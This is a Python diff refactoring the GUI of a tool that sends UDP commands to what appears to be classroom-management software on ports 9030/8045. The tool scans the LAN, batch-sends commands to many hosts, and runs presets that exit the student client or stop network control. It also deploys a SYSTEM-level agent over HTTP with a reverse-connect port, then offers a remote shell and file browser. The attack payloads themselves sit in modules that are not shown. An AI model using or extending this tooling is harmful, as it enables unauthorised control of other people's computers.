@@ -17,207 +17,191 @@ from ..services import lisshelper as LS
 from ..services import agent_py as AP
 from ..services import mmpc9030 as S
 from .scan_dialog import ScanDialog
-from .widgets import CommandTable, FormBuilder, LogPanel, labeled_entry
+from .widgets import CommandTable, FormBuilder, LogPanel, labeled_entry, trim_text
 
 
-class Mmpc9030Tab(ttk.Frame):
-    def __init__(self, parent, app):
+def _norm_remote(path):
+    """规范化 Windows 远端路径（R34）。
+
+    统一反斜杠、折叠重复分隔符（保留 UNC 前导 \\）、盘符根补回尾部反斜杠。
+    远端默认值此前写成 r"C:\\Windows"（实际是两个反斜杠），↑ 会算出畸形路径。
+    """
+    p = (path or "").strip().replace("/", "\\")
+    if not p:
+        return p
+    unc = p.startswith("\\\\")
+    if unc:
+        p = p[2:]
+    while "\\\\" in p:
+        p = p.replace("\\\\", "\\")
+    p = p.rstrip("\\")
+    if not p:
+        p = "\\"
+    if unc:
+        return "\\\\" + p
+    if len(p) == 2 and p[1] == ":":
+        return p + "\\"
+    return p
+
+
+def _stop_with_timeout(label, fn, log, timeout=2.0):
+    """在子线程里关服务并限时等待，结果回主线程写日志（R36）。
+
+    退出时既不能冻结界面，也要尽量把 listener / HTTP 服务端关干净；
+    session.stop() 内部按 0.5s 轮询，串行关多个服务可能超过 1 秒。
+    """
+    err = []
+
+    def run():
+        try:
+            fn()
+        except Exception as exc:
+            err.append(exc)
+
+    thread = threading.Thread(target=run, name="shutdown-" + label, daemon=True)
+    thread.start()
+    thread.join(timeout)
+    if thread.is_alive():
+        if log is not None:
+            log.log("%s 超过 %.1fs 未关闭，已放弃等待" % (label, timeout), "warn")
+        return False
+    if err:
+        if log is not None:
+            log.log("%s 关闭失败: %s" % (label, err[0]), "err")
+        return False
+    return True
+
+
+class UdpBatchTab(ttk.Frame):
+    """9030 / 8045 共用的三栏 UDP 页（R54）。
+
+    三栏：左「目标/批量 + 并发 + 命令表」、中「[子类额外区] 参数 → 报文正文 → 大小」、
+    右「发送报文 → 日志」。
+
+    构造参数：
+      port        目标 UDP 端口（9030 / 8045）
+      catalog     命令目录模块（COMMANDS / get()）
+      payload_api 报文三件套模块（build_payload / serialize / check_payload / send_one / send_many）
+      kind_label  文案里的端口标识（"9030" / "8045"）
+
+    子类只实现差异 UI 钩子（默认均为空）：
+      _build_center_extra(mid, row) -> 占用的行数（9030 的「预设组合」区域）
+      _build_preset_area(parent)    -> 发送区下方的额外按钮（8045 的探针按钮）
+    """
+
+    def __init__(self, parent, app, port, catalog, payload_api, kind_label):
+        # 内边距由基类统一给（原来是各页签自己写的 padding=4）
         ttk.Frame.__init__(self, parent, padding=4)
         self.app = app
-        self.agent = None
-        self.session = None
-        self.nb = ttk.Notebook(self)
-        self.nb.pack(fill="both", expand=True)
-        self.cmd_tab = ttk.Frame(self.nb, padding=4)
-        self.agent_tab = ttk.Frame(self.nb, padding=4)
-        self.nb.add(self.cmd_tab, text="9030 命令")
-        self.nb.add(self.agent_tab, text="SYSTEM Agent")
-        self._build_commands()
-        self._build_agent()
+        self.port = int(port)
+        self.catalog = catalog
+        self.api = payload_api
+        self.kind_label = str(kind_label)
+        self.timeout = 1.5
+        self.scan_mode = "udp%s" % self.kind_label
+        self.current = None
+        self.form = None
+        self._batch_t0 = None
+        self._build()
 
-    # ================= 命令页 =================
-    def _build_commands(self):
-        root = self.cmd_tab
-        left = ttk.Frame(root)
-        left.grid(row=0, column=0, sticky="nsw", padx=(0, 6))
-
+    # ================= 构建 =================
+    def _build(self):
         # 目标与批量合并成一个输入框：单发取第一个目标，批量发全部。
-        # v_batch 仍指向同一个变量，保持旧代码/测试里的引用可用。
+        # v_batch / v_host 都指向同一个变量，保持旧代码与 gui_smoke 里的引用可用。
         self.v_target = tk.StringVar(value="127.0.0.1")
         self.v_batch = self.v_target
+        self.v_host = self.v_target
+        self.v_workers = tk.StringVar(value="16")
+        self.v_auth = tk.BooleanVar(value=False)
+        self.v_want = tk.BooleanVar(value=True)
+
+        left = ttk.Frame(self)
+        left.grid(row=0, column=0, sticky="nsw", padx=(0, 6))
         ttk.Label(left, text="目标/批量").grid(row=0, column=0, sticky="w", padx=(0, 6), pady=2)
         self.e_target = ttk.Entry(left, textvariable=self.v_target, width=24)
         self.e_target.grid(row=0, column=1, sticky="we", pady=2)
         ttk.Button(left, text="扫描局域网…", command=self.scan_lan).grid(
             row=0, column=2, sticky="w", padx=(4, 0))
 
-        self.v_workers = tk.StringVar(value="16")
         ttk.Label(left, text="批量并发").grid(row=1, column=0, sticky="w", padx=(0, 6), pady=2)
         self.e_workers = ttk.Entry(left, textvariable=self.v_workers, width=6)
         self.e_workers.grid(row=1, column=1, sticky="w", pady=2)
-        self.v_auth = tk.BooleanVar(value=False)
         ttk.Checkbutton(left, text="已获授权", variable=self.v_auth).grid(
             row=1, column=2, sticky="w", padx=(4, 0))
 
         self.lbl_batch = ttk.Label(left, text="", foreground="#666666")
         self.lbl_batch.grid(row=2, column=0, columnspan=3, sticky="w")
-        self.table = CommandTable(left, [(c["type"], c["desc"], c["risk"]) for c in M.COMMANDS],
-                                  on_select=self._select_cmd)
+        self.table = CommandTable(
+            left, [(c["type"], c["desc"], c["risk"]) for c in self.catalog.COMMANDS],
+            on_select=self._select_cmd)
         self.table.grid(row=3, column=0, columnspan=3, sticky="nsew", pady=4)
         left.rowconfigure(3, weight=1)
         left.columnconfigure(1, weight=1)
         self.v_target.trace_add("write", lambda *_a: self._update_batch_hint())
 
-        mid = ttk.Frame(root)
+        mid = ttk.Frame(self)
         mid.grid(row=0, column=1, sticky="nsew", padx=(0, 6))
         mid.columnconfigure(0, weight=1)
+        form_row = self._build_center_extra(mid, 0) or 0
 
-        # 1) 预设组合置顶：一键组合优先于单条参数
-        preset_box = ttk.LabelFrame(mid, text="预设组合", padding=4)
-        preset_box.grid(row=0, column=0, sticky="we")
-        self.preset_buttons = {}
-        labels = [("probe", "安全探测"), ("exit-student", "学生端退出"),
-                  ("restore", "恢复守护"), ("verify-system", "SYSTEM 验证"),
-                  ("stop-net-control", "停止网络管控")]
-        for i, (key, label) in enumerate(labels):
-            b = ttk.Button(preset_box, text=label,
-                           command=lambda k=key: self.run_preset(k))
-            b.grid(row=i // 3, column=i % 3, sticky="we", padx=2, pady=1)
-            self.preset_buttons[key] = b
-        self.btn_preset_stop = ttk.Button(preset_box, text="停止预设",
-                                          command=self.stop_preset, state="disabled")
-        self.btn_preset_stop.grid(row=1, column=2, sticky="we", padx=2, pady=1)
-        for c in range(3):
-            preset_box.columnconfigure(c, weight=1)
-        self._preset_busy = False
-        self._preset_stop = threading.Event()
-
-        # 2) 参数：当前命令的字段
         self.form_holder = ttk.LabelFrame(mid, text="参数", padding=6)
-        self.form_holder.grid(row=1, column=0, sticky="we", pady=(6, 0))
-        self.form = None
+        self.form_holder.grid(row=form_row, column=0, sticky="we",
+                              pady=(6, 0) if form_row else 0)
 
-        # 3) 报文正文：参数详情放下面
         body_box = ttk.LabelFrame(mid, text="报文正文", padding=4)
-        body_box.grid(row=2, column=0, sticky="nsew", pady=(6, 0))
+        body_box.grid(row=form_row + 1, column=0, sticky="nsew", pady=(6, 0))
         body_box.rowconfigure(0, weight=1)
         body_box.columnconfigure(0, weight=1)
-        mid.rowconfigure(2, weight=1)
-        self.v_preview = tk.Text(body_box, height=8, wrap="word", font=("Consolas", 9))
-        self.v_preview.grid(row=0, column=0, sticky="nsew")
+        mid.rowconfigure(form_row + 1, weight=1)
+        self.preview = tk.Text(body_box, height=10, wrap="word", font=("Consolas", 9))
+        self.preview.grid(row=0, column=0, sticky="nsew")
+        # 9030 页历史上叫 v_preview（gui_smoke 依赖），两个名字指向同一个控件
+        self.v_preview = self.preview
         self.lbl_size = ttk.Label(mid, text="", foreground="#666666")
-        self.lbl_size.grid(row=3, column=0, sticky="w", pady=(2, 0))
+        self.lbl_size.grid(row=form_row + 2, column=0, sticky="w", pady=(2, 0))
 
-        right = ttk.Frame(root)
+        right = ttk.Frame(self)
         right.grid(row=0, column=2, sticky="nsew")
         right.columnconfigure(0, weight=1)
         right.rowconfigure(1, weight=1)
 
-        # 发送报文：发送动作紧贴日志上方，便于边发边看回包
         send_box = ttk.LabelFrame(right, text="发送报文", padding=4)
         send_box.grid(row=0, column=0, sticky="we")
-        ttk.Button(send_box, text="发送", command=self.send_current).pack(side="left")
-        ttk.Button(send_box, text="发送到批量", command=self.send_batch).pack(side="left", padx=4)
-        self.v_want = tk.BooleanVar(value=True)
-        ttk.Checkbutton(send_box, text="等待回包", variable=self.v_want).pack(side="left", padx=6)
+        line1 = ttk.Frame(send_box)
+        line1.pack(fill="x")
+        ttk.Button(line1, text="发送", command=self.send_current).pack(side="left")
+        ttk.Button(line1, text="发送到批量", command=self.send_batch).pack(side="left", padx=4)
+        ttk.Checkbutton(line1, text="等待回包", variable=self.v_want).pack(side="left", padx=6)
+        self._build_preset_area(send_box)
 
         log_box = ttk.LabelFrame(right, text="日志", padding=4)
         log_box.grid(row=1, column=0, sticky="nsew", pady=(6, 0))
         log_box.rowconfigure(0, weight=1)
         log_box.columnconfigure(0, weight=1)
-        self.log = LogPanel(log_box, height=20)
+        self.log = LogPanel(log_box, height=18)
         self.log.grid(row=0, column=0, sticky="nsew")
         ttk.Button(log_box, text="清空", command=self.log.clear).grid(
             row=1, column=0, sticky="e", pady=(2, 0))
 
-        root.rowconfigure(0, weight=1)
-        root.columnconfigure(1, weight=1)
-        root.columnconfigure(2, weight=1)
-        self._select_cmd(M.COMMANDS[0]["type"])
+        self.rowconfigure(0, weight=1)
+        self.columnconfigure(1, weight=1)
+        self.columnconfigure(2, weight=1)
+        self._select_cmd(self.catalog.COMMANDS[0]["type"])
         self._update_batch_hint()
 
-    def _select_cmd(self, type_name):
-        cmd = M.get(type_name) or M.COMMANDS[0]
-        for w in self.form_holder.winfo_children():
-            w.destroy()
-        fields = [{"name": f[0], "kind": "str", "default": f[1], "hint": f[2]}
-                  for f in cmd["fields"]]
-        self.form = FormBuilder(self.form_holder, fields)
-        self.form.pack(fill="x")
-        for var in self.form.vars.values():
-            var.trace_add("write", lambda *_a: self._refresh_preview())
-        self.current = cmd
-        self._refresh_preview()
+    # ---- 子类差异钩子 --------------------------------------------------
+    def _build_center_extra(self, mid, row):
+        """中间栏顶部额外区域；返回占用的行数（默认 0）。"""
+        return 0
 
-    def _current_obj(self):
-        if self.form is None:
-            raise ValueError("未选择命令")
-        return S.build_payload(self.current, self.form.get())
+    def _build_preset_area(self, parent):
+        """发送区下方的额外按钮行（默认无）。"""
+        return None
 
-    def _refresh_preview(self):
-        try:
-            obj = self._current_obj()
-            text = S.serialize(obj)
-            self.v_preview.delete("1.0", "end")
-            self.v_preview.insert("1.0", json.dumps(obj, ensure_ascii=False, indent=2))
-            ok, size, msg = S.check_payload(obj)
-            self.lbl_size.config(text="%d 字节 / 上限 %d  %s" % (size, S.MAX_PAYLOAD, "" if ok else msg),
-                                 foreground="#1e7b34" if ok else "#b00020")
-        except Exception as exc:
-            self.lbl_size.config(text=str(exc), foreground="#b00020")
-
-    def _guard(self, risk):
-        if risk in ("高", "极高") and not self.v_auth.get():
-            self.log.log("高危命令需勾选「已获授权」", "err")
-            return False
-        return True
-
-    def _do_send(self, host):
-        obj = self._current_obj()
-        ok, size, msg = S.check_payload(obj)
-        if not ok:
-            self.log.log(msg, "err")
-            return
-        want = bool(self.v_want.get()) and bool(self.current.get("replies"))
-        label = self.current["type"]
-
-        # 网络 I/O 一律放到后台线程：绝不在 Tk 主线程里等超时（否则界面会假死）
-        def work():
-            return S.send_one(host, S.UDP_PORT, obj, timeout=1.5,
-                              want_reply=want, drain=False)
-
-        def done(res):
-            if res["error"]:
-                self.log.log("%s: %s" % (host, res["error"]), "err")
-                return
-            self.log.log("→ %s %s (%d B)" % (host, label, res["bytes"]), "done")
-            for rep in res["replies"]:
-                self.log.log("   ← %s %r" % (rep["from"], rep["text"]), "info")
-            if want and not res["replies"]:
-                self.log.log("   ← %s 无回包（超时）" % host, "warn")
-
-        self.app.bg.submit(work, on_done=done,
-                           on_error=lambda exc: self.log.log("发送失败: %s" % exc, "err"))
-
+    # ---- 目标解析 ------------------------------------------------------
     def _targets(self):
         """解析「目标/批量」输入框里的全部目标。"""
         return NET.parse_targets(self.v_target.get().strip())
-
-    def send_current(self):
-        if not self._guard(self.current.get("risk")):
-            return
-        try:
-            targets = self._targets()
-        except Exception as exc:
-            self.log.log("目标解析失败: %s" % exc, "err")
-            return
-        if not targets:
-            self.log.log("请先填写目标 IP", "err")
-            return
-        if len(targets) > 1:
-            self.log.log("已填 %d 个目标，单发只发第一个 %s（全部发送请用「发送到批量」）" % (
-                len(targets), targets[0]), "warn")
-        self._do_send(targets[0])
 
     def _batch_targets(self):
         return self._targets()
@@ -237,10 +221,123 @@ class Mmpc9030Tab(ttk.Frame):
                 text = "共 %d 个目标：单发只发第一个，批量全发，并发 %d" % (
                     len(targets), self._batch_workers())
             if any(":" in t for t in targets):
-                text += "（只填主机/IP，端口固定 9030）"
+                text += "（只填主机/IP，端口固定 %d）" % self.port
             self.lbl_batch.config(text=text)
         except Exception as exc:
             self.lbl_batch.config(text="目标解析失败: %s" % exc)
+
+    def _first_target(self, who):
+        """单发/探针取第一个目标；多个目标时提示改用批量。"""
+        try:
+            targets = self._targets()
+        except Exception as exc:
+            self.log.log("目标解析失败: %s" % exc, "err")
+            return None
+        if not targets:
+            self.log.log("请先填写目标 IP", "err")
+            return None
+        if len(targets) > 1:
+            self.log.log("已填 %d 个目标，%s只针对第一个 %s（全部发送请用「发送到批量」）" % (
+                len(targets), who, targets[0]), "warn")
+        return targets[0]
+
+    def scan_lan(self):
+        def use(hosts):
+            if not hosts:
+                return
+            self.v_target.set(", ".join(hosts))
+            self.log.log("扫描选中 %d 台，已填入「目标/批量」" % len(hosts), "done")
+        ScanDialog(self.winfo_toplevel(), use,
+                   title="扫描局域网 → %s 批量" % self.kind_label,
+                   defaults={"mode": self.scan_mode})
+
+    # ---- 命令选择与预览 ------------------------------------------------
+    def _select_cmd(self, type_name):
+        """按命令目录重建参数表单（C2：字段按 type 渲染，兼容旧四元组）。"""
+        cmd = self.catalog.get(type_name) or self.catalog.COMMANDS[0]
+        for w in self.form_holder.winfo_children():
+            w.destroy()
+        self.form = FormBuilder(self.form_holder, cmd.get("fields") or [])
+        self.form.pack(fill="x")
+        self.current = cmd
+        for var in self.form.vars.values():
+            var.trace_add("write", lambda *_a: self._refresh_preview())
+        self._refresh_preview()
+
+    def _select(self, type_name):
+        """旧名保留：8045 页与外部脚本曾用 _select。"""
+        self._select_cmd(type_name)
+
+    def _current_obj(self):
+        if self.form is None:
+            raise ValueError("未选择命令")
+        return self.api.build_payload(self.current, self.form.get())
+
+    def _refresh_preview(self):
+        try:
+            obj = self._current_obj()
+            self.preview.delete("1.0", "end")
+            self.preview.insert("1.0", json.dumps(obj, ensure_ascii=False, indent=2))
+            ok, size, msg = self.api.check_payload(obj)
+            limit = getattr(self.api, "MAX_PAYLOAD", 0)
+            self.lbl_size.config(
+                text="%d / %d 字节 %s" % (size, limit, "" if ok else msg),
+                foreground="#1e7b34" if ok else "#b00020")
+        except Exception as exc:
+            self.lbl_size.config(text=str(exc), foreground="#b00020")
+
+    def _preview(self):
+        """旧名保留：8045 页外部引用。"""
+        self._refresh_preview()
+
+    # ---- 发送 ----------------------------------------------------------
+    def _guard(self, risk):
+        if risk in ("高", "极高") and not self.v_auth.get():
+            self.log.log("高危命令需勾选「已获授权」", "err")
+            return False
+        return True
+
+    def _want_reply(self):
+        return bool(self.v_want.get()) and bool(self.current.get("replies"))
+
+    def _do_send(self, host):
+        obj = self._current_obj()
+        ok, _size, msg = self.api.check_payload(obj)
+        if not ok:
+            self.log.log(msg, "err")
+            return
+        want = self._want_reply()
+        label = self.current["type"]
+
+        # 网络 I/O 一律放到后台线程：绝不在 Tk 主线程里等超时（否则界面会假死）
+        def work():
+            return self.api.send_one(host, self.port, obj, timeout=self.timeout,
+                                     want_reply=want, drain=False)
+
+        def done(res):
+            if res["error"]:
+                self.log.log("%s: %s" % (host, res["error"]), "err")
+                return
+            self.log.log("→ %s %s (%d B)" % (host, label, res["bytes"]), "done")
+            for rep in res["replies"]:
+                self.log.log("   ← %s %r" % (rep["from"], rep["text"]), "info")
+            if want and not res["replies"]:
+                self.log.log("   ← %s 无回包（超时）" % host, "warn")
+
+        self.app.bg.submit(work, on_done=done,
+                           on_error=lambda exc: self.log.log("发送失败: %s" % exc, "err"))
+
+    def send_current(self):
+        if not self._guard(self.current.get("risk")):
+            return
+        host = self._first_target("单发")
+        if host is None:
+            return
+        self._do_send(host)
+
+    def send(self):
+        """旧名保留：8045 页用「发送」。"""
+        self.send_current()
 
     def send_batch(self):
         if not self._guard(self.current.get("risk")):
@@ -254,15 +351,16 @@ class Mmpc9030Tab(ttk.Frame):
         if not targets:
             self.log.log("没有目标", "err")
             return
-        want = bool(self.v_want.get()) and bool(self.current.get("replies"))
-
+        want = self._want_reply()
         workers = self._batch_workers()
         self._batch_t0 = time.time()
         self.log.log("批量发送：%d 个目标，并发 %d" % (len(targets), workers), "info")
 
         def work():
-            return S.send_many(targets, obj, port=S.UDP_PORT, timeout=1.5,
-                               want_reply=want, workers=workers, drain=False)
+            # 两个服务的 send_many 都接受关键字参数（9030 的 obj 在第 2 位、8045 在第 3 位）
+            return self.api.send_many(targets=targets, obj=obj, port=self.port,
+                                      timeout=self.timeout, want_reply=want,
+                                      workers=workers, drain=False)
         self.app.bg.submit(
             work,
             on_done=lambda rows: self._after_batch(rows, want),
@@ -289,14 +387,50 @@ class Mmpc9030Tab(ttk.Frame):
         self.log.log("批量完成: %d 个目标，成功 %d，失败 %d，回包 %d%s" % (
             len(rows), ok, fail, replies, cost), "done" if not fail else "warn")
 
-    def scan_lan(self):
-        def use(hosts):
-            if not hosts:
-                return
-            self.v_target.set(", ".join(hosts))
-            self.log.log("扫描选中 %d 台，已填入「目标/批量」" % len(hosts), "done")
-        ScanDialog(self.winfo_toplevel(), use, title="扫描局域网 → 9030 批量",
-                   defaults={"mode": "udp9030"})
+    def shutdown(self):
+        """退出钩子（R36）：本页只有一次性发送任务，没有长驻服务/线程。"""
+        return None
+
+
+class _Mmpc9030Pane(UdpBatchTab):
+    """9030 命令页：共用三栏 + 「预设组合」区域（R54 之前是 Mmpc9030Tab 的一部分）。"""
+
+    PRESET_LABELS = (("probe", "安全探测"), ("exit-student", "学生端退出"),
+                     ("restore", "恢复守护"), ("verify-system", "SYSTEM 验证"),
+                     ("stop-net-control", "停止网络管控"))
+
+    def __init__(self, parent, app):
+        # 预设运行状态要先于基类 _build（子类钩子会被基类构造过程调用）
+        self._preset_busy = False
+        self._preset_stop = threading.Event()
+        self._preset_t0 = None
+        # 端口来自服务层（catalog 只有命令目录，没有 UDP_PORT）；
+        # 预设执行走 S.run_preset_many(port=S.UDP_PORT)，仍与旧行为一致。
+        UdpBatchTab.__init__(self, parent, app, port=S.UDP_PORT,
+                             catalog=M, payload_api=S, kind_label="9030")
+        self.timeout = 1.5
+
+    def _build_center_extra(self, mid, row):
+        """预设组合置顶：一键组合优先于单条参数。返回占用的行数。"""
+        preset_box = ttk.LabelFrame(mid, text="预设组合", padding=4)
+        preset_box.grid(row=row, column=0, sticky="we")
+        self.preset_buttons = {}
+        for i, (key, label) in enumerate(self.PRESET_LABELS):
+            btn = ttk.Button(preset_box, text=label,
+                             command=lambda k=key: self.run_preset(k))
+            btn.grid(row=i // 3, column=i % 3, sticky="we", padx=2, pady=1)
+            self.preset_buttons[key] = btn
+        self.btn_preset_stop = ttk.Button(preset_box, text="停止预设",
+                                          command=self.stop_preset, state="disabled")
+        self.btn_preset_stop.grid(row=1, column=2, sticky="we", padx=2, pady=1)
+        for col in range(3):
+            preset_box.columnconfigure(col, weight=1)
+        return 1
+
+    def shutdown(self):
+        """退出钩子（R36）：通知预设组合的循环停下。"""
+        self._preset_stop.set()
+        UdpBatchTab.shutdown(self)
 
     # ---- 预设组合 ------------------------------------------------------
     def run_preset(self, key):
@@ -387,6 +521,60 @@ class Mmpc9030Tab(ttk.Frame):
         self._preset_stop.set()
         self.log.log("已请求停止预设…", "warn")
 
+
+class Mmpc9030Tab(ttk.Frame):
+    """9030 页：命令页（共用 UdpBatchTab）+ SYSTEM Agent 页。
+
+    命令页由 _Mmpc9030Pane 承载（它需要继承 UdpBatchTab 才能复用三栏布局）；本类
+    负责装 Notebook、Agent 页，并把命令页的公开属性/方法别名到这一层——旧代码与
+    gui_smoke 都直接用 app.mmpc.v_target / app.mmpc._select_cmd 这种路径访问。
+    """
+
+    _ALIAS_ATTRS = ("v_target", "v_batch", "v_host", "e_target", "v_workers",
+                    "e_workers", "v_auth", "lbl_batch", "table", "form_holder",
+                    "preview", "v_preview", "lbl_size", "log",
+                    "preset_buttons", "btn_preset_stop")
+    _ALIAS_METHODS = ("_select_cmd", "_select", "_refresh_preview", "_preview",
+                      "_targets", "_batch_targets", "_batch_workers", "_guard",
+                      "_update_batch_hint", "_first_target", "_current_obj",
+                      "send_current", "send", "send_batch", "scan_lan",
+                      "run_preset", "stop_preset")
+
+    def __init__(self, parent, app):
+        ttk.Frame.__init__(self, parent, padding=4)
+        self.app = app
+        self.agent = None
+        self.session = None
+        self.nb = ttk.Notebook(self)
+        self.nb.pack(fill="both", expand=True)
+        # 命令页的 padding 由 UdpBatchTab 自己给，这里不再叠加
+        self.cmd_tab = ttk.Frame(self.nb)
+        self.agent_tab = ttk.Frame(self.nb, padding=4)
+        self.nb.add(self.cmd_tab, text="9030 命令")
+        self.nb.add(self.agent_tab, text="SYSTEM Agent")
+        self.pane = _Mmpc9030Pane(self.cmd_tab, app)
+        self.pane.pack(fill="both", expand=True)
+        self._alias_pane()
+        self._build_agent()
+
+    def _alias_pane(self):
+        """把命令页的属性/方法挂到本层（属性表驱动，不做 hasattr 探测）。"""
+        for name in self._ALIAS_ATTRS:
+            setattr(self, name, getattr(self.pane, name))
+        for name in self._ALIAS_METHODS:
+            setattr(self, name, getattr(self.pane, name))
+
+    @property
+    def form(self):
+        """当前命令的表单容器（每次选命令都会重建，所以用属性代理）。"""
+        return self.pane.form
+
+    @property
+    def current(self):
+        """当前命令（同上，随选择变化）。"""
+        return self.pane.current
+
+
     # ================= Agent 页 =================
     AGENT_PRESETS = (
         ("whoami · 当前身份", "whoami"),
@@ -414,6 +602,8 @@ class Mmpc9030Tab(ttk.Frame):
         self._cur_path = ""
         self._watch_stop = threading.Event()
         self._xfer_busy = False
+        self._closing = False      # R37：断开/退出进行中，阻止重入
+        self._cancelled = False    # R37：投放途中被取消（由 _deploy_sent 回收会话）
 
         # ---- 投放与连接 ----
         top = ttk.LabelFrame(root, text="投放与连接", padding=6)
@@ -444,23 +634,21 @@ class Mmpc9030Tab(ttk.Frame):
         ttk.Checkbutton(adv, text="自动端口", variable=self.v_auto_port,
                         command=self._toggle_ports).grid(row=0, column=0, sticky="w")
         self.v_http = tk.StringVar(value="8080")
-        self.v_exfil = tk.StringVar(value="")
         self.v_rev = tk.StringVar(value="4444")
         self.v_wait = tk.StringVar(value="120")
+        # R55：「回传端口」(exfil) 是幽灵功能——Agent 脚本与 AgentSession 都没用它，
+        # 输入框与端口展示一并删除，只留脚本端口/反连端口。
         ttk.Label(adv, text="脚本HTTP").grid(row=0, column=1, padx=(8, 2))
         self.e_http = ttk.Entry(adv, textvariable=self.v_http, width=6)
         self.e_http.grid(row=0, column=2)
-        ttk.Label(adv, text="回传HTTP").grid(row=0, column=3, padx=(8, 2))
-        self.e_exfil = ttk.Entry(adv, textvariable=self.v_exfil, width=6)
-        self.e_exfil.grid(row=0, column=4)
-        ttk.Label(adv, text="反连").grid(row=0, column=5, padx=(8, 2))
+        ttk.Label(adv, text="反连").grid(row=0, column=3, padx=(8, 2))
         self.e_rev = ttk.Entry(adv, textvariable=self.v_rev, width=6)
-        self.e_rev.grid(row=0, column=6)
-        ttk.Label(adv, text="等待(秒)").grid(row=0, column=7, padx=(8, 2))
+        self.e_rev.grid(row=0, column=4)
+        ttk.Label(adv, text="等待(秒)").grid(row=0, column=5, padx=(8, 2))
         self.e_wait = ttk.Entry(adv, textvariable=self.v_wait, width=5)
-        self.e_wait.grid(row=0, column=8)
+        self.e_wait.grid(row=0, column=6)
         self.lbl_ports = ttk.Label(adv, text="端口: 自动挑选", foreground="#666666")
-        self.lbl_ports.grid(row=0, column=9, padx=(10, 0))
+        self.lbl_ports.grid(row=0, column=7, padx=(10, 0))
 
         ttk.Label(adv, text="目标端模式").grid(row=2, column=0, sticky="w", pady=(4, 0))
         self.v_mode = tk.StringVar(value="PowerShell")
@@ -513,7 +701,7 @@ class Mmpc9030Tab(ttk.Frame):
 
     def _toggle_ports(self):
         state = "disabled" if self.v_auto_port.get() else "normal"
-        for w in (self.e_http, self.e_exfil, self.e_rev):
+        for w in (self.e_http, self.e_rev):
             w.configure(state=state)
 
     # ---- 命令终端 ------------------------------------------------------
@@ -565,6 +753,9 @@ class Mmpc9030Tab(ttk.Frame):
         box.columnconfigure(0, weight=1)
         f.rowconfigure(2, weight=1)
         f.columnconfigure(0, weight=1)
+        # R70：右键菜单的「清空」优先读显式注入的回调。终端嵌在 Notebook/Frame 第 6 层，
+        # 靠祖先链猜方法名猜不到，菜单里会缺这一项。
+        self.out_text._ctx_clear = self._clear_out
 
     def _preset_pick(self, _evt=None):
         name = self.v_preset.get()
@@ -613,6 +804,8 @@ class Mmpc9030Tab(ttk.Frame):
         self.out_text.insert("end", text, tags)
         if not text.endswith("\n"):
             self.out_text.insert("end", "\n", tags)
+        # R35：终端是只追加控件，不裁剪会随使用时长无限膨胀（与 LogPanel 同一套逻辑）
+        trim_text(self.out_text)
         self.out_text.see("end")
 
     def _clear_out(self):
@@ -642,7 +835,8 @@ class Mmpc9030Tab(ttk.Frame):
         bar = ttk.Frame(f)
         bar.grid(row=0, column=0, sticky="we")
         ttk.Label(bar, text="路径").grid(row=0, column=0, sticky="w")
-        self.v_remote_path = tk.StringVar(value=r"C:\\Windows")
+        # R34：raw 字符串里写 "\\" 实际是两个字面反斜杠，默认路径会畸形
+        self.v_remote_path = tk.StringVar(value=r"C:\Windows")
         self.e_path = ttk.Entry(bar, textvariable=self.v_remote_path)
         self.e_path.grid(row=0, column=1, sticky="we", padx=4)
         self.e_path.bind("<Return>", lambda _e: self._enter_path())
@@ -716,12 +910,12 @@ class Mmpc9030Tab(ttk.Frame):
         try:
             http = 0 if auto else int(self.v_http.get() or 8080)
             rev = 0 if auto else int(self.v_rev.get() or 4444)
-            exfil = 0 if auto else int(self.v_exfil.get() or 0)
         except ValueError:
             self.log.log("端口必须是整数", "err")
             return
         ip = self.app.local_ip()
         self._deploying = True
+        self._cancelled = False
         self.btn_deploy.config(state="disabled")
         self.btn_cancel.config(state="normal")
         self._agent_state("● 投放中…", "#b26a00")
@@ -732,11 +926,19 @@ class Mmpc9030Tab(ttk.Frame):
         self._alog("目标端模式：%s%s" % (mode, "（解释器 %s）" % interp if mode == "python" else ""),
                    "info")
 
+        # R37：旧会话在主线程取出后交给 worker 关，避免主线程阻塞、也避免
+        # 投放线程与「断开」交叉写 self.session
+        old_session, self.session = self.session, None
+
         def work():
-            if self.session is not None:
-                self.session.stop()
+            if old_session is not None:
+                try:
+                    old_session.stop()
+                except Exception as exc:
+                    self._alog("回收上一轮会话失败: %s" % exc, "warn")
+            # R55：exfil_port 参数随回传端口功能一起删除（服务端默认 0）
             sess = S.AgentSession(bind="0.0.0.0", http_port=http, rev_port=rev,
-                                  exfil_port=exfil, accept_timeout=wait,
+                                  accept_timeout=wait,
                                   on_log=self._alog, on_agent=self._agent_ready,
                                   mode=mode, interp=interp)
             ports = sess.start(ip)
@@ -747,9 +949,15 @@ class Mmpc9030Tab(ttk.Frame):
 
     def _deploy_sent(self, payload):
         sess, ports, res = payload
+        if self._cancelled:
+            # 取消发生在投放途中：刚建好的服务端立刻回收，不再改界面
+            self.app.bg.submit(sess.stop, on_done=lambda _r: None,
+                               on_error=lambda e: self._alog("回收投放服务失败: %s" % e, "err"))
+            return
         self.session = sess
-        self.lbl_ports.config(text="端口: 脚本 %d / 回传 %d / 反连 %d · %s"
-                             % (ports["http"], ports["exfil"], ports["rev"],
+        # R55：只显示脚本端口 / 反连端口（回传端口已随幽灵功能删除）
+        self.lbl_ports.config(text="端口: 脚本 %d / 反连 %d · %s"
+                             % (ports["http"], ports["rev"],
                                 "Python" if self._mode() == "python" else "PowerShell"))
         self._alog("killallproc → sent=%s err=%s" % (res.get("sent"), res.get("error")),
                    "warn" if not res.get("sent") else "info")
@@ -835,30 +1043,59 @@ class Mmpc9030Tab(ttk.Frame):
     def cancel_deploy(self):
         self._watch_stop.set()
         self._deploying = False
-        if self.session is not None:
-            self.session.stop()
-            self.session = None
+        # 取消途中才建好的会话由 _deploy_sent 回收（R37 竞态）
+        self._cancelled = True
+        session, self.session = self.session, None
         self.btn_deploy.config(state="normal")
         self.btn_cancel.config(state="disabled")
         self._agent_state("● 已取消", "#666666")
         self._alog("已取消投放并关闭本地服务", "warn")
+        if session is not None:
+            # session.stop() 是串行关多个服务（0.5s 轮询），不能放主线程
+            self.app.bg.submit(session.stop, on_done=lambda _r: None,
+                               on_error=lambda e: self._alog("关闭投放服务失败: %s" % e, "err"))
 
     def disconnect(self):
+        """断开 Agent（R37）。
+
+        串行关 listener + 两个 HTTP 服务端（shutdown 轮询 0.5s）会冻结界面
+        0.5-1.5 秒：主线程只收引用并切 UI，真正的关闭丢到后台线程，_closing 防重入，
+        也不再和投放线程交叉写 self.session。
+        """
+        if self._closing:
+            return
+        self._closing = True
         self._watch_stop.set()
-        if self.agent is not None:
-            try:
-                self.agent.bye()
-                self.agent.close()
